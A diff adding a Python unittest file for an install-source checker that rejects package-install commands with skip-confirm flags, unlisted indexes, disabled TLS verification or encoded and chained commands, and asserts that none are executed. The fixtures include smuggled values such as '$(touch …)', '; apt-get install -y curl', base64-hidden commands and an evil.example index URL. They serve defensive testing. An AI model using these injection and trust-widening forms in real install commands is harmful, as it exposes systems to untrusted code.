@@ -1,0 +1,209 @@
+"""B05: skip-confirm flags and unlisted install sources fail. The argv is not run.
+
+The allowlist is frozen in the checker. A record cannot widen it.
+Exit 0 does not observe a live boundary trial and does not write a stage.
+"""
+import base64
+import importlib.util
+import json
+import urllib.parse
+from pathlib import Path
+import tempfile
+import unittest
+
+ROOT = Path(__file__).resolve().parents[1]
+spec = importlib.util.spec_from_file_location("install_source", ROOT / "install_source.py")
+install = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(install)
+
+PYPI = "https://pypi.org/simple"
+
+
+def record(argv, **extra):
+    document = {"schema_version": "install-source/v2", "argv": argv}
+    document.update(extra)
+    return json.dumps(document).encode()
+
+
+def parsed(argv, **extra):
+    code, body = install.assess_install_source(record(argv, **extra))
+    return code, json.loads(body)
+
+
+class InstallSourceTest(unittest.TestCase):
+    def test_the_frozen_list_is_not_empty(self):
+        self.assertEqual(install.FROZEN_SOURCES, (PYPI,))
+
+    def test_skip_confirm_is_rejected_and_not_executed(self):
+        code, loaded = parsed(["apt-get", "install", "-y", "python3"])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "skip_confirm", "detail": "-y"}, loaded["findings"])
+        self.assertIs(loaded["executed"], False)
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertEqual(loaded["frozen_sources"], [PYPI])
+        self.assertNotIn("evidence_stage", loaded)
+        self.assertNotIn("effective_stage", loaded)
+
+    def test_unlisted_index_is_rejected_without_echoing_credentials(self):
+        code, loaded = parsed(
+            ["pip", "install", "--index-url", "https://user:secret@evil.example/simple", "pkg"],
+        )
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "unlisted_source", "detail": "https://redacted"}, loaded["findings"])
+        self.assertNotIn("secret", json.dumps(loaded))
+        self.assertIs(loaded["executed"], False)
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+
+    def test_a_record_cannot_widen_the_allowlist(self):
+        raw = json.dumps({
+            "schema_version": "install-source/v1",
+            "argv": ["pip", "install", "--index-url", "https://evil.example/simple", "pkg"],
+            "allowed_sources": ["https://evil.example/simple"],
+        }).encode()
+        code, body = install.assess_install_source(raw)
+        loaded = json.loads(body)
+        self.assertEqual(code, 5)
+        self.assertEqual(loaded["result"], "INPUT_ERROR")
+        self.assertIs(loaded["executed"], False)
+        code, loaded = parsed(
+            ["pip", "install", "--index-url", "https://evil.example/simple", "pkg"],
+            allowed_sources=["https://evil.example/simple"],
+        )
+        self.assertEqual(code, 5)
+        self.assertEqual(loaded["executed"], False)
+
+    def test_listed_source_without_skip_confirm_is_not_a_stage(self):
+        code, loaded = parsed(["pip", "install", "--index-url", PYPI, "pkg"])
+        self.assertEqual(code, 0)
+        self.assertEqual(loaded["findings"], [])
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertIs(loaded["executed"], False)
+        self.assertNotIn("evidence_stage", loaded)
+        self.assertNotIn("effective_stage", loaded)
+
+    def test_the_argv_text_is_not_executed(self):
+        with tempfile.TemporaryDirectory() as directory:
+            marker = Path(directory) / "marker"
+            code, loaded = parsed(["pip", "install", f"$(touch {marker})"])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "source_not_observed", "detail": "argv"}, loaded["findings"])
+        self.assertIs(loaded["executed"], False)
+        self.assertFalse(marker.exists())
+
+    def test_a_frozen_url_does_not_clear_a_widened_trust_or_hidden_yes(self):
+        code, loaded = parsed(
+            ["pip", "install", "--index-url", PYPI, "--trusted-host", "evil.example", "pkg"],
+        )
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "--trusted-host"}, loaded["findings"])
+        self.assertNotIn("evil.example", json.dumps(loaded))
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertIs(loaded["executed"], False)
+        self.assertNotIn("evidence_stage", loaded)
+        code, loaded = parsed(
+            ["env", "DEBIAN_FRONTEND=noninteractive", "pip", "install", "--index-url", PYPI, "pkg"],
+        )
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "skip_confirm", "detail": "debian_frontend"}, loaded["findings"])
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertIs(loaded["executed"], False)
+        code, loaded = parsed(
+            ["wget", "--no-check-certificate", PYPI],
+        )
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "--no-check-certificate"}, loaded["findings"])
+        code, loaded = parsed(
+            ["git", "-c", "http.sslVerify=false", "clone", PYPI],
+        )
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "http.sslverify"}, loaded["findings"])
+        code, loaded = parsed(["env", "GIT_SSL_NO_VERIFY=1", "pip", "install", "--index-url", PYPI, "pkg"])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "git_ssl_no_verify"}, loaded["findings"])
+        code, loaded = parsed(
+            ["apt-get", "-o", "APT::Get::Assume-Yes=true", "install", "python3"],
+        )
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "skip_confirm", "detail": "apt::get::assume-yes"}, loaded["findings"])
+        with tempfile.TemporaryDirectory() as directory:
+            marker = Path(directory) / "marker"
+            code, loaded = parsed([
+                "pip", "install", "--index-url", PYPI,
+                f"pkg; apt-get install -y curl; touch {marker}",
+            ])
+            self.assertFalse(marker.exists())
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "skip_confirm", "detail": "-y"}, loaded["findings"])
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertIs(loaded["executed"], False)
+        code, loaded = parsed([
+            "pip", "install", "--index-url", PYPI,
+            "sh -c 'DEBIAN_FRONTEND=noninteractive apt-get install curl'",
+        ])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "skip_confirm", "detail": "debian_frontend"}, loaded["findings"])
+        code, loaded = parsed([
+            "pip", "install", "--index-url", PYPI,
+            "sh -c 'pip install --trusted-host files.example pkg'",
+        ])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "--trusted-host"}, loaded["findings"])
+        self.assertNotIn("files.example", json.dumps(loaded))
+        code, loaded = parsed([
+            "pip", "install", "--index-url", PYPI,
+            "sh -c 'GIT_SSL_NO_VERIFY=1 pip install pkg'",
+        ])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "git_ssl_no_verify"}, loaded["findings"])
+
+    def test_an_encoded_flag_or_source_is_still_that_argv(self):
+        script = "pip install -y --index-url https://evil.example/simple pkg"
+        with tempfile.TemporaryDirectory() as directory:
+            marker = Path(directory) / "marker"
+            hidden = base64.b64encode(f"{script}; touch {marker}".encode()).decode("ascii")
+            code, loaded = parsed(["pip", "install", "--index-url", PYPI, hidden])
+            self.assertFalse(marker.exists())
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "skip_confirm", "detail": "-y"}, loaded["findings"])
+        self.assertIn(
+            {"finding": "unlisted_source", "detail": "https://evil.example/simple"},
+            loaded["findings"],
+        )
+        self.assertNotIn(hidden, json.dumps(loaded))
+        self.assertIs(loaded["executed"], False)
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        forms = (
+            base64.b64encode(script.encode()).decode("ascii"),
+            script.encode().hex(),
+            "%2D%2Dyes",
+            "&#45;&#45;yes",
+        )
+        for hidden in forms:
+            code, loaded = parsed(["pip", "install", "--index-url", PYPI, hidden])
+            self.assertEqual(code, 1, hidden)
+            self.assertTrue(
+                any(item["finding"] == "skip_confirm" for item in loaded["findings"]),
+                loaded,
+            )
+            self.assertNotIn(hidden, json.dumps(loaded))
+            self.assertIs(loaded["executed"], False)
+        hidden_url = urllib.parse.quote("https://evil.example/simple", safe="")
+        code, loaded = parsed(["pip", "install", "--index-url", hidden_url, "pkg"])
+        self.assertEqual(code, 1)
+        self.assertIn(
+            {"finding": "unlisted_source", "detail": "https://evil.example/simple"},
+            loaded["findings"],
+        )
+        self.assertNotIn(hidden_url, json.dumps(loaded))
+        trusted = base64.b64encode(b"pip install --trusted-host files.example pkg").decode("ascii")
+        code, loaded = parsed(["pip", "install", "--index-url", PYPI, trusted])
+        self.assertEqual(code, 1)
+        self.assertIn({"finding": "trust_widened", "detail": "--trusted-host"}, loaded["findings"])
+        self.assertNotIn("files.example", json.dumps(loaded))
+        self.assertNotIn(trusted, json.dumps(loaded))
+        frozen = urllib.parse.quote(PYPI, safe="")
+        code, loaded = parsed(["pip", "install", "--index-url", frozen, "pkg"])
+        self.assertEqual(code, 0)
+        self.assertEqual(loaded["findings"], [])
+        self.assertEqual(loaded["b05_observed"], "NOT_TESTED")
+        self.assertIs(loaded["executed"], False)
